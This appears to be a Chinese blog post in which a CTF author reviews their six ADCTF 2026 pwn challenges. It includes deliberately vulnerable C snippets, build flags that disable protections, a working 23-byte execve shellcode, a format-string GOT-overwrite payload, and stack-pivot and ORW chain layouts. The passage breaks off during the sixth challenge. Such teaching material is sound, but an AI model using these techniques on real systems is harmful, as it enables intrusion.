@@ -1,0 +1,306 @@
+<!DOCTYPE html><html lang="zh-CN" data-theme="light"><head><meta charset="UTF-8"><meta http-equiv="X-UA-Compatible" content="IE=edge"><meta name="viewport" content="width=device-width, initial-scale=1.0,viewport-fit=cover"><title>ADCTF 2026 pwn 出题复盘：从 ret2win 到 FSOP | LAD</title><meta name="author" content="LAIANDI"><meta name="copyright" content="LAIANDI"><meta name="format-detection" content="telephone=no"><meta name="theme-color" content="ffffff"><meta name="description" content="这是我第一次给工作室的比赛完整出 pwn，六道题 最开始想的是把题出得基础一点，先让人愿意做下去；但赛前大家都在防 agent，我也跟着把复杂度一点点往上加，赛后统计出来：badge 13 解，plugin 9 解，banner 和 bastion 各 1 解，draft 和 ghost 0 解，这个结果我不太满意 比赛规则是只允许 AI 对话、不允许 agent 操控，AI 还能帮选手讲思路、给">
+<meta property="og:type" content="article">
+<meta property="og:title" content="ADCTF 2026 pwn 出题复盘：从 ret2win 到 FSOP">
+<meta property="og:url" content="https://lzoveladzjy.top/2026/12/30/adctf2026-pwn-authoring/index.html">
+<meta property="og:site_name" content="LAD">
+<meta property="og:description" content="这是我第一次给工作室的比赛完整出 pwn，六道题 最开始想的是把题出得基础一点，先让人愿意做下去；但赛前大家都在防 agent，我也跟着把复杂度一点点往上加，赛后统计出来：badge 13 解，plugin 9 解，banner 和 bastion 各 1 解，draft 和 ghost 0 解，这个结果我不太满意 比赛规则是只允许 AI 对话、不允许 agent 操控，AI 还能帮选手讲思路、给">
+<meta property="og:locale" content="zh_CN">
+<meta property="og:image" content="https://lzoveladzjy.top/img/ctf-mashiro-cover.jpg">
+<meta property="article:published_time" content="2026-12-30T13:30:00.000Z">
+<meta property="article:modified_time" content="2026-12-30T12:59:07.404Z">
+<meta property="article:author" content="LAIANDI">
+<meta property="article:tag" content="ctf">
+<meta property="article:tag" content="pwn">
+<meta property="article:tag" content="出题">
+<meta property="article:tag" content="ADCTF">
+<meta name="twitter:card" content="summary">
+<meta name="twitter:image" content="https://lzoveladzjy.top/img/ctf-mashiro-cover.jpg"><script type="application/ld+json">{
+  "@context": "https://schema.org",
+  "@type": "BlogPosting",
+  "headline": "ADCTF 2026 pwn 出题复盘：从 ret2win 到 FSOP",
+  "url": "https://lzoveladzjy.top/2026/12/30/adctf2026-pwn-authoring/",
+  "image": "https://lzoveladzjy.top/img/ctf-mashiro-cover.jpg",
+  "datePublished": "2026-12-30T13:30:00.000Z",
+  "dateModified": "2026-12-30T12:59:07.404Z",
+  "author": [
+    {
+      "@type": "Person",
+      "name": "LAIANDI",
+      "url": "https://lzoveladzjy.top"
+    }
+  ]
+}</script><link rel="shortcut icon" href="/img/favicon-avatar.ico"><link rel="canonical" href="https://lzoveladzjy.top/2026/12/30/adctf2026-pwn-authoring/index.html"><link rel="preconnect" href="//cdn.jsdelivr.net"/><link rel="preconnect" href="//busuanzi.ibruce.info"/><link rel="stylesheet" href="/css/index.css?v=5.5.4"><link rel="stylesheet" href="https://cdn.jsdelivr.net/npm/@fortawesome/fontawesome-free@7.1.0/css/all.min.css"><link rel="stylesheet" href="https://cdn.jsdelivr.net/npm/@fancyapps/ui@6.1.9/dist/fancybox/fancybox.min.css" media="print" onload="this.media='all'"><script>
+    (() => {
+      
+    const saveToLocal = {
+      set: (key, value, ttl) => {
+        if (!ttl) return
+        const expiry = Date.now() + ttl * 86400000
+        localStorage.setItem(key, JSON.stringify({ value, expiry }))
+      },
+      get: key => {
+        const itemStr = localStorage.getItem(key)
+        if (!itemStr) return undefined
+        const { value, expiry } = JSON.parse(itemStr)
+        if (Date.now() > expiry) {
+          localStorage.removeItem(key)
+          return undefined
+        }
+        return value
+      }
+    }
+
+    window.btf = {
+      saveToLocal,
+      getScript: (url, attr = {}) => new Promise((resolve, reject) => {
+        const script = document.createElement('script')
+        script.src = url
+        script.async = true
+        Object.entries(attr).forEach(([key, val]) => script.setAttribute(key, val))
+        script.onload = script.onreadystatechange = () => {
+          if (!script.readyState || /loaded|complete/.test(script.readyState)) resolve()
+        }
+        script.onerror = reject
+        document.head.appendChild(script)
+      }),
+      getCSS: (url, id) => new Promise((resolve, reject) => {
+        const link = document.createElement('link')
+        link.rel = 'stylesheet'
+        link.href = url
+        if (id) link.id = id
+        link.onload = link.onreadystatechange = () => {
+          if (!link.readyState || /loaded|complete/.test(link.readyState)) resolve()
+        }
+        link.onerror = reject
+        document.head.appendChild(link)
+      }),
+      addGlobalFn: (key, fn, name = false, parent = window) => {
+        if (!false && key.startsWith('pjax')) return
+        const globalFn = parent.globalFn || {}
+        globalFn[key] = globalFn[key] || {}
+        globalFn[key][name || Object.keys(globalFn[key]).length] = fn
+        parent.globalFn = globalFn
+      }
+    }
+  
+      
+      const activateDarkMode = () => {
+        document.documentElement.setAttribute('data-theme', 'dark')
+        if (document.querySelector('meta[name="theme-color"]') !== null) {
+          document.querySelector('meta[name="theme-color"]').setAttribute('content', '#0d0d0d')
+        }
+      }
+      const activateLightMode = () => {
+        document.documentElement.setAttribute('data-theme', 'light')
+        if (document.querySelector('meta[name="theme-color"]') !== null) {
+          document.querySelector('meta[name="theme-color"]').setAttribute('content', 'ffffff')
+        }
+      }
+
+      btf.activateDarkMode = activateDarkMode
+      btf.activateLightMode = activateLightMode
+
+      const theme = saveToLocal.get('theme')
+    
+          theme === 'dark' ? activateDarkMode() : theme === 'light' ? activateLightMode() : null
+        
+      
+      const asideStatus = saveToLocal.get('aside-status')
+      if (asideStatus !== undefined) {
+        document.documentElement.classList.toggle('hide-aside', asideStatus === 'hide')
+      }
+    
+      
+    const detectApple = () => {
+      if (/iPad|iPhone|iPod|Macintosh/.test(navigator.userAgent)) {
+        document.documentElement.classList.add('apple')
+      }
+    }
+    detectApple()
+  
+    })()
+  </script><script>const GLOBAL_CONFIG = {
+  root: '/',
+  algolia: undefined,
+  localSearch: {"path":"/search.xml","preload":true,"top_n_per_article":1,"unescape":false,"pagination":{"enable":false,"hitsPerPage":8},"languages":{"hits_empty":"未找到符合您查询的内容：${query}","hits_stats":"共找到 ${hits} 篇文章"}},
+  translate: undefined,
+  highlight: {"plugin":"highlight.js","highlightCopy":true,"highlightLang":true,"highlightHeightLimit":100000,"highlightFullpage":false,"highlightMacStyle":false},
+  copy: {
+    success: '复制成功',
+    error: '复制失败',
+    noSupport: '浏览器不支持'
+  },
+  relativeDate: {
+    homepage: false,
+    post: false
+  },
+  runtime: '',
+  dateSuffix: {
+    just: '刚刚',
+    min: '分钟前',
+    hour: '小时前',
+    day: '天前',
+    month: '个月前'
+  },
+  copyright: undefined,
+  lightbox: 'fancybox',
+  Snackbar: undefined,
+  infinitegrid: {
+    js: 'https://cdn.jsdelivr.net/npm/@egjs/infinitegrid@4.13.0/dist/infinitegrid.min.js',
+    buttonText: '加载更多'
+  },
+  isPhotoFigcaption: false,
+  islazyloadPlugin: false,
+  isAnchor: false,
+  percent: {
+    toc: true,
+    rightside: false,
+  },
+  autoDarkmode: false
+}</script><script id="config-diff">var GLOBAL_CONFIG_SITE = {
+  title: 'ADCTF 2026 pwn 出题复盘：从 ret2win 到 FSOP',
+  isHighlightShrink: false,
+  isToc: false,
+  pageType: 'post'
+}</script><link rel="stylesheet" href="/css/code-block.css?v=20261211-1"><link rel="stylesheet" href="/fonts/noto-serif-sc/noto-serif-sc.css"><link rel="stylesheet" href="/css/custom.css?v=20261227-4"><meta name="generator" content="Hexo 7.3.0"></head><body><div id="sidebar"><div id="menu-mask"></div><div id="sidebar-menus"><div class="avatar-img text-center"><img src="/./img/6.jpg" onerror="this.onerror=null;this.src='/img/friend_404.gif'" alt="avatar"/></div><div class="site-data text-center"><a href="/archives/"><div class="headline">文章</div><div class="length-num">20</div></a><a href="/tags/"><div class="headline">标签</div><div class="length-num">27</div></a></div><div class="menus_items"><div class="menus_item"><a class="site-page" href="/"><i class="fa-fw fas fa-home"></i><span> 主页</span></a></div><div class="menus_item"><a class="site-page" href="/archives/"><i class="fa-fw fas fa-archive"></i><span> 归档</span></a></div><div class="menus_item"><a class="site-page" href="/tags/"><i class="fa-fw fas fa-tags"></i><span> 标签</span></a></div><div class="menus_item"><a class="site-page" href="/2026/04/09/caidan/"><i class="fa-fw fas fa-utensils"></i><span> 菜单</span></a></div><div class="menus_item"><span class="site-page group"><i class="fa-fw fas fa-list"></i><span> 列表</span><i class="fas fa-chevron-down"></i></span><ul class="menus_item_child"><li><a class="site-page child" href="/changelog/"><i class="fa-fw fas fa-history"></i><span> 更新日志</span></a></li><li><a class="site-page child" href="/shuoshuo/"><i class="fa-fw fas fa-comment-dots"></i><span> 说说</span></a></li><li><a class="site-page child" href="/link/"><i class="fa-fw fas fa-link"></i><span> 友情链接</span></a></li><li><a class="site-page child" href="/about/"><i class="fa-fw fas fa-heart"></i><span> 关于</span></a></li></ul></div></div></div></div><div class="post" id="body-wrap"><header class="post-bg" id="page-header" style="background-image: url(/img/ctf-mashiro-top.jpg);"><nav id="nav"><span id="blog-info"><a class="nav-site-title" href="/"><img class="site-icon" src="/./img/6.jpg" alt="Logo"><span class="site-name">LAD</span></a><a class="nav-page-title" href="/"><span class="site-name">ADCTF 2026 pwn 出题复盘：从 ret2win 到 FSOP</span><span class="site-name"><i class="fa-solid fa-circle-arrow-left"></i><span>  返回首页</span></span></a></span><div id="menus"><div id="search-button"><span class="site-page social-icon search"><i class="fas fa-search fa-fw"></i><span> 搜索</span></span></div><div class="menus_items"><div class="menus_item"><a class="site-page" href="/"><i class="fa-fw fas fa-home"></i><span> 主页</span></a></div><div class="menus_item"><a class="site-page" href="/archives/"><i class="fa-fw fas fa-archive"></i><span> 归档</span></a></div><div class="menus_item"><a class="site-page" href="/tags/"><i class="fa-fw fas fa-tags"></i><span> 标签</span></a></div><div class="menus_item"><a class="site-page" href="/2026/04/09/caidan/"><i class="fa-fw fas fa-utensils"></i><span> 菜单</span></a></div><div class="menus_item"><span class="site-page group"><i class="fa-fw fas fa-list"></i><span> 列表</span><i class="fas fa-chevron-down"></i></span><ul class="menus_item_child"><li><a class="site-page child" href="/changelog/"><i class="fa-fw fas fa-history"></i><span> 更新日志</span></a></li><li><a class="site-page child" href="/shuoshuo/"><i class="fa-fw fas fa-comment-dots"></i><span> 说说</span></a></li><li><a class="site-page child" href="/link/"><i class="fa-fw fas fa-link"></i><span> 友情链接</span></a></li><li><a class="site-page child" href="/about/"><i class="fa-fw fas fa-heart"></i><span> 关于</span></a></li></ul></div></div><div id="toggle-menu"><span class="site-page"><i class="fas fa-bars fa-fw"></i></span></div></div></nav><div id="post-info"><h1 class="post-title">ADCTF 2026 pwn 出题复盘：从 ret2win 到 FSOP</h1><div id="post-meta"><div class="meta-firstline"><span class="post-meta-date"><i class="far fa-calendar-alt fa-fw post-meta-icon"></i><span class="post-meta-label">发表于</span><time class="post-meta-date-created" datetime="2026-12-30T13:30:00.000Z" title="发表于 2026-12-30 21:30:00">2026-12-30</time><span class="post-meta-separator">|</span><i class="fas fa-history fa-fw post-meta-icon"></i><span class="post-meta-label">更新于</span><time class="post-meta-date-updated" datetime="2026-12-30T12:59:07.404Z" title="更新于 2026-12-30 20:59:07">2026-12-30</time></span><span class="post-meta-categories"><span class="post-meta-separator">|</span><i class="fas fa-inbox fa-fw post-meta-icon"></i><a class="post-meta-categories" href="/categories/CTF/">CTF</a></span></div><div class="meta-secondline"><span class="post-meta-separator">|</span><span class="post-meta-pv-cv" id="" data-flag-title=""><i class="far fa-eye fa-fw post-meta-icon"></i><span class="post-meta-label">浏览量:</span><span id="busuanzi_value_page_pv"><i class="fa-solid fa-spinner fa-spin"></i></span></span></div></div></div></header><main class="layout" id="content-inner"><div id="post"><article class="container post-content" id="article-container"><p>这是我第一次给工作室的比赛完整出 pwn，六道题</p>
+<p>最开始想的是把题出得基础一点，先让人愿意做下去；但赛前大家都在防 agent，我也跟着把复杂度一点点往上加，赛后统计出来：badge 13 解，plugin 9 解，banner 和 bastion 各 1 解，draft 和 ghost 0 解，这个结果我不太满意</p>
+<p>比赛规则是只允许 AI 对话、不允许 agent 操控，AI 还能帮选手讲思路、给模板，但找偏移、调栈、调堆、验证链还是得自己来，防 agent 的设计没挡住对话，先把人挡住了</p>
+<p>六道题是这样分布的：</p>
+<table>
+<thead>
+<tr>
+<th>题目</th>
+<th>难度</th>
+<th>考点</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>badge</td>
+<td>Easy</td>
+<td>ret2win</td>
+</tr>
+<tr>
+<td>plugin</td>
+<td>Easy</td>
+<td>RWX + shellcode</td>
+</tr>
+<tr>
+<td>banner</td>
+<td>Normal</td>
+<td>格式化字符串 + GOT</td>
+</tr>
+<tr>
+<td>bastion</td>
+<td>Normal</td>
+<td>栈迁移</td>
+</tr>
+<tr>
+<td>draft</td>
+<td>Hard</td>
+<td>libc 泄漏 + ORW</td>
+</tr>
+<tr>
+<td>ghost</td>
+<td>Expert</td>
+<td>UAF + tcache + FSOP</td>
+</tr>
+</tbody></table>
+<span id="more"></span>
+
+<p>badge 是最简单的一题，感觉只要做了的人都是苗姐😋，题面是 2019 年实习生写的访客登记系统，名字输入框没做长度限制，核心就三行：</p>
+<figure class="highlight c"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line"><span class="type">char</span> buf[<span class="number">0x20</span>];</span><br><span class="line">read(<span class="number">0</span>, buf, <span class="number">0x100</span>);</span><br><span class="line"><span class="built_in">printf</span>(<span class="string">&quot;姓名：%s\n&quot;</span>, buf);</span><br></pre></td></tr></table></figure>
+
+<p>保护是 Partial RELRO、No canary、NX、No PIE，二进制 strip 过，<code>strings</code> 里直接有 <code>cat /flag</code>，反查能找到一个 <code>system(&quot;cat /flag&quot;)</code> 的后门函数，偏移 <code>0x20 + 8 = 40</code>，覆盖返回地址跳过去就完事</p>
+<p>编译参数：</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line">gcc -o badge badge.c \</span><br><span class="line">    -no-pie -fno-stack-protector -O0 -s \</span><br><span class="line">    -fcf-protection=none -Wno-stringop-overflow</span><br></pre></td></tr></table></figure>
+
+<p>有两个地方花了心思</p>
+<p>第一个是 <code>force_align_arg_pointer</code>直接跳到函数入口时 <code>rsp % 16 == 0</code>，<code>system</code> 里的 <code>movaps</code> 会崩，加上这个属性，编译器会在函数开头对齐栈，这个坑下一题自己写 ROP 还会撞上，正好在这里先埋个伏笔</p>
+<p>第二个是地址 <code>build.sh</code> 里特意留了一句注释：</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment"># 注意：修改编译选项会改变 backdoor 地址，solve.py 里的地址要同步更新</span></span><br></pre></td></tr></table></figure>
+
+<p>因为开了 <code>-s</code> 加 <code>-no-pie</code>，地址是固定的，题解里直接写死，但这也意味着以后重编译必须同步改题解，出题时觉得是小事，后来发现这是最容易忘的一步</p>
+<p>plugin 看起来像溢出题，其实不是，题面是个“插件加载器”，README 写着 *Absolutely safe. Trust me.*核心逻辑：</p>
+<figure class="highlight c"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br></pre></td><td class="code"><pre><span class="line">mem = mmap(<span class="literal">NULL</span>, <span class="number">0x1000</span>, PROT_READ | PROT_WRITE | PROT_EXEC, ...);</span><br><span class="line">n = read(<span class="number">0</span>, mem, <span class="number">0x20</span>);</span><br><span class="line"><span class="keyword">for</span> (i = <span class="number">0</span>; i &lt; n; i++)</span><br><span class="line">    ((<span class="type">unsigned</span> <span class="type">char</span> *)mem)[i] ^= <span class="number">0x42</span>;</span><br><span class="line">((<span class="type">void</span> (*)(<span class="type">void</span>))mem)();</span><br></pre></td></tr></table></figure>
+
+<p>它本来就打算执行你发的字节，所以问题变成“怎么在 32 字节里塞一段能用的 shellcode”</p>
+<p>两个限制：输入会逐字节 XOR <code>0x42</code>，直接发原始 shellcode 执行的是乱码；最多读 32 字节，而 <code>shellcraft.sh()</code> 在 amd64 上是 48 字节，会被截断</p>
+<p>预期解是手写 23 字节的 <code>execve(&quot;/bin/sh&quot;, NULL, NULL)</code>：</p>
+<figure class="highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br></pre></td><td class="code"><pre><span class="line">shellcode = (</span><br><span class="line">    <span class="string">b&quot;\x48\x31\xf6&quot;</span>                              <span class="comment"># xor rsi, rsi</span></span><br><span class="line">    <span class="string">b&quot;\x56&quot;</span>                                      <span class="comment"># push rsi</span></span><br><span class="line">    <span class="string">b&quot;\x48\xbf\x2f\x62\x69\x6e\x2f\x2f\x73\x68&quot;</span>  <span class="comment"># mov rdi, &quot;//bin/sh&quot;</span></span><br><span class="line">    <span class="string">b&quot;\x57&quot;</span>                                      <span class="comment"># push rdi</span></span><br><span class="line">    <span class="string">b&quot;\x54\x5f&quot;</span>                                  <span class="comment"># push rsp; pop rdi</span></span><br><span class="line">    <span class="string">b&quot;\x6a\x3b\x58&quot;</span>                              <span class="comment"># push 0x3b; pop rax</span></span><br><span class="line">    <span class="string">b&quot;\x99&quot;</span>                                      <span class="comment"># cdq</span></span><br><span class="line">    <span class="string">b&quot;\x0f\x05&quot;</span>                                  <span class="comment"># syscall</span></span><br><span class="line">)</span><br><span class="line"><span class="keyword">assert</span> <span class="built_in">len</span>(shellcode) == <span class="number">23</span></span><br></pre></td></tr></table></figure>
+
+<p>发之前 <code>xor(shellcode, 0x42)</code>，<code>sendline</code> 补的 <code>\n</code> 解码后落在 <code>syscall</code> 后面，<code>execve</code> 成功之后根本执行不到，所以不影响</p>
+<p>NX 保护的是栈和堆，<code>mmap(PROT_EXEC)</code> 出来的内存不受影响；看到 NX 不一定只能 ROP，实际 9 人解出，比预期高一点，只要见过 RWX 段，这题就不算难</p>
+<p>banner 是第一次碰格式化字符串的题</p>
+<figure class="highlight c"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br></pre></td><td class="code"><pre><span class="line"><span class="type">char</span> title[<span class="number">0x100</span>];</span><br><span class="line"><span class="type">char</span> sign[<span class="number">0x100</span>];</span><br><span class="line"></span><br><span class="line">read_input(title, <span class="number">0x100</span>);</span><br><span class="line"><span class="built_in">printf</span>(title);          <span class="comment">// 第一次</span></span><br><span class="line">read_input(sign, <span class="number">0x100</span>);</span><br><span class="line"><span class="built_in">printf</span>(sign);           <span class="comment">// 第二次</span></span><br></pre></td></tr></table></figure>
+
+<p>两次都把用户输入当格式串，保护是 Partial RELRO + No PIE，GOT 可写、地址固定，基本就是冲着 GOT 去的</p>
+<p>这里有个设计上的取舍，如果只给一次 <code>printf</code>，选手要么泄漏 libc 再算 <code>system</code>，要么用 one-gadget，对 Normal 难度来说太重<br>所以我在程序里放了一个从来没被调用过的函数，只执行 <code>system(&quot;true&quot;)</code>：<br>好像还是有点难😁</p>
+<figure class="highlight c"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line"><span class="type">void</span> __attribute__((noinline)) _unused(<span class="type">void</span>) &#123;</span><br><span class="line">    system(<span class="string">&quot;true&quot;</span>);</span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
+
+<p>它唯一的作用是让二进制链上 <code>system@plt</code>，这样 <code>printf@got</code> 可以直接改成 <code>system@plt</code>，不用泄漏</p>
+<p>预期解分三步：先用 <code>%p</code> 找输入缓冲区对应的参数偏移，实测 <code>%38$p</code> 就是填进去的 8 个 <code>A</code>；第一次输入用 <code>fmtstr_payload(38, &#123;printf@got: system@plt&#125;)</code> 改 GOT；第二次输入 <code>/bin/sh</code>，这时 <code>printf(sign)</code> 实际调用的是 <code>system(sign)</code></p>
+<figure class="highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br></pre></td><td class="code"><pre><span class="line">payload = fmtstr_payload(<span class="number">38</span>, &#123;<span class="number">0x404010</span>: <span class="number">0x401040</span>&#125;)</span><br><span class="line">io.sendline(payload)</span><br><span class="line">io.recvuntil(<span class="string">&quot;署名：&quot;</span>.encode())</span><br><span class="line">io.sendline(<span class="string">b&quot;/bin/sh&quot;</span>)</span><br></pre></td></tr></table></figure>
+
+<p>为什么第一次写 GOT、第二次才生效？因为 GOT 的解析发生在调用入口：第一次 <code>printf</code> 已经进 libc 了，写到一半不会改变当前这次调用；等它返回，第二次 <code>printf</code> 才会读到新的 GOT 值</p>
+<p>很多人知道“改 GOT 能拿 shell”，但说不清为什么第一次不行、第二次行，赛前我把这题标成 Normal，是觉得考点只有格式串 + GOT；<br>实际它同时考了找偏移、算地址、手动构造 <code>%hn</code> payload 和利用第二次 <code>printf</code> 的时机，对第一次碰 fmtstr 的人来说是完整的一条链，最后只有 1 人解出，现在看它更接近 Hard<br>我真的不是故意的😭</p>
+<p>bastion 是整场最容易被低估的一题，题面是一台 2015 年的跳板机，只允许 <code>whoami</code> 和 <code>ls</code>，漏洞在 <code>copy_to_stack</code>：</p>
+<figure class="highlight c"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br></pre></td><td class="code"><pre><span class="line"><span class="type">static</span> <span class="type">void</span> <span class="title function_">copy_to_stack</span><span class="params">(<span class="type">char</span> *dst)</span></span><br><span class="line">&#123;</span><br><span class="line">    <span class="built_in">memcpy</span>(dst, cmd, <span class="number">0x30</span>);   <span class="comment">// dst 是 run_command 里的 char buf[0x20]</span></span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
+
+<p><code>0x20</code> 的缓冲区拷 <code>0x30</code>，刚好覆盖 <code>buf</code>、saved rbp、saved ret，多一个字节都没有，栈上放不下 ROP 链</p>
+<p>但 <code>cmd</code> 这个全局数组有 <code>0x100</code> 字节，而且 <code>cmd_log</code> 在它前面留了 4KB，所以预期解是栈迁移：</p>
+<figure class="highlight text"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">buf[0x20] | saved rbp | saved ret</span><br><span class="line">          | cmd+0x28  | leave; ret</span><br></pre></td></tr></table></figure>
+
+<p>第一次 <code>leave</code> 把 <code>rsp</code> 指到 saved ret，<code>ret</code> 跳到 <code>leave; ret</code>；第二次 <code>leave</code> 把 <code>rsp</code> 搬到 <code>cmd+0x28</code>，之后的链就在 <code>.bss</code> 里执行：</p>
+<figure class="highlight text"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">read(0, cmd+0x90, 0x10)   # 写入 &quot;/bin/sh\0&quot;</span><br><span class="line">system(cmd+0x90)</span><br></pre></td></tr></table></figure>
+
+<p>这题在本地测试时踩了两个坑，最后都写进了编译参数</p>
+<p>一个是 <code>-Wl,-z,now</code>，迁移后 <code>rsp</code> 在 <code>.bss</code>，如果 <code>system@plt</code> 还没绑定，懒绑定会在 <code>rsp</code> 下面分配 xsave 区（本机约 <code>0x9e0</code> 字节）<code>.bss</code> 空间不够就直接 SIGSEGV，加 <code>-z now</code> 让所有 PLT 在启动时绑好</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br></pre></td><td class="code"><pre><span class="line">gcc -o bastion bastion.c \</span><br><span class="line">    -no-pie -fno-stack-protector -O0 \</span><br><span class="line">    -fcf-protection=none -Wno-stringop-overflow \</span><br><span class="line">    -Wl,-z,now</span><br></pre></td></tr></table></figure>
+
+<p><code>build.sh</code> 里我把原因写成了注释，就是怕以后自己忘了为什么加这一行</p>
+<p>另一个是 <code>cmd</code> 前面那 4KB <code>cmd_log</code>，<code>system</code> 自己的栈帧要往下长，这块日志缓冲正好提供空间，这个不是设计出来的，是本地调试时发现“不加就崩”，回头才想明白为什么</p>
+<p>这两个点不是为了防选手，而是本地测试真的踩过，如果只按常规 ROP 写，远程会莫名其妙地崩，而且崩得没有规律</p>
+<p>赛前觉得 bastion 考的是栈迁移，选手会了 <code>leave; ret</code> 就能做；实际它还同时考了链布局、<code>system</code> 栈空间、两次 <code>read</code> 和“命令不在白名单”这个正常现象，最后只有 1 人解出，和 banner 一样，wssb😭</p>
+<p>draft 题面是个记事本，贴太长会“转储现场”：</p>
+<figure class="highlight c"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br></pre></td><td class="code"><pre><span class="line"><span class="type">char</span> buf[<span class="number">0x40</span>];</span><br><span class="line">n = read(<span class="number">0</span>, buf, <span class="number">0x200</span>);</span><br><span class="line"><span class="keyword">if</span> (n &gt; <span class="keyword">sizeof</span>(buf)) &#123;</span><br><span class="line">    write(<span class="number">1</span>, buf, <span class="keyword">sizeof</span>(buf));   <span class="comment">// 泄 0x40 字节</span></span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
+
+<p>没 canary，但程序装了 seccomp，只杀 <code>execve</code>，也没有 <code>system</code>，所以只能走 ORW</p>
+<p>第一个坑是偏移，看源码会觉得是 <code>0x40 + 8 = 72</code>，但反汇编里 <code>buf</code> 在 <code>rbp-0x50</code>：</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br></pre></td><td class="code"><pre><span class="line">sub    $0x50,%rsp</span><br><span class="line">lea    -0x50(%rbp),%rax</span><br><span class="line">call   read@plt</span><br><span class="line">mov    %rax,-0x8(%rbp)     # ssize_t n</span><br></pre></td></tr></table></figure>
+
+<p>编译器为了放 <code>ssize_t n</code>，把 <code>buf</code> 挪到了 <code>rbp-0x50</code>，真实偏移是 <code>0x50 + 8 = 88</code>，这种“源码和汇编对不上”的题，比单纯堆 gadget 更接近真实漏洞分析</p>
+<p>第二个坑是泄漏方式，要用 <code>write(1, puts@got, 8)</code>，不能用 <code>puts(puts@got)</code>，<code>puts</code> 遇到 <code>\x00</code> 就停，libc 地址里随机一个零字节就会把泄漏截短，泄漏完还要回跳到 <code>main</code>，否则没有第二次输入机会</p>
+<p>第三个坑是路径<code>open(&quot;/flag&quot;)</code> 的字符串必须用 <code>send(b&quot;/flag\x00&quot;)</code>，不能用 <code>sendline</code>多出来的 <code>\n</code> 会让 <code>open</code> 直接失败，而且失败得很安静——你只会看到读出来是空的</p>
+<p>完整的 ORW 链：</p>
+<figure class="highlight text"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br></pre></td><td class="code"><pre><span class="line">read(0, scratch, 6)  -&gt; 写入 &quot;/flag\0&quot;</span><br><span class="line">open(scratch, 0)</span><br><span class="line">read(3, scratch, 0x100)</span><br><span class="line">write(1, scratch, 0x100)</span><br></pre></td></tr></table></figure>
+
+<p>libc 固定在 2.35，用 <code>patchelf</code> 绑自带的 <code>ld</code> 和 <code>libc.so.6</code>：</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">patchelf --set-interpreter ./ld-linux-x86-64.so.2 \</span><br><span class="line">         --set-rpath . ./draft</span><br></pre></td></tr></table></figure>
+
+<p>这题原来是整场的分水岭，预期是“能独立写出泄漏 → 回跳 → ORW 的人，基本就具备打真实 pwn 题的能力”，实际 0 解，说明这个门槛对这次选手还是太高；不是题坏了，是它应该被放到 Hard 之后</p>
+<p>ghost 题面是便签本，删除功能“测试过很多次，不会残留”，实际上 <code>del</code> 里确实有 <code>free</code> 和 <code>memset</code>，问题出在“复制”：</p>
+<figure class="highlight c"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br></pre></td><td class="code"><pre><span class="line"><span class="type">static</span> <span class="type">void</span> <span class="title function_">dup_note</span><span class="params">(<span class="type">void</span>)</span></span><br><span class="line">&#123;</span><br><span class="line">    notes[dst] = notes[src];   <span class="comment">// 48 字节结构体整体浅拷贝</span></span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
+
+<p><code>struct note</code> 里有一个裸指针 <code>char *data</code>，复制之后两个槽位指向同一块堆；删掉其中一个，另一个就拿着野指针，<code>show</code> 是 UAF 读，<code>edit</code> 是 UAF 写，加上 <code>show</code> 用的是 <code>write(1, data, size)</code>，不会在 <code>\0</code> 停下，一次能把整个 chunk 读干净</p>
+<p>保护是 Full RELRO + PIE + NX，libc 2.35，<code>__free_hook</code> &#x2F; <code>__malloc_hook</code> 在这个版本已经没了，GOT 和 hook 两条老路都断，只能打 FSOP</p>
+<p>编译：</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br></pre></td><td class="code"><pre><span class="line">gcc -o ghost ghost.c \</span><br><span class="line">    -fPIE -pie -Wl,-z,relro,-z,now \</span><br><span class="line">    -fno-stack-protector -O0 -s -fcf-protection=none</span><br><span class="line"></span><br><span class="line">patchelf --set-interpreter ./ld-linux-x86-64.so.2 \</span><br><span class="line">         --set-rpath . ./ghost</span><br></pre></td></tr></table></figure>
+
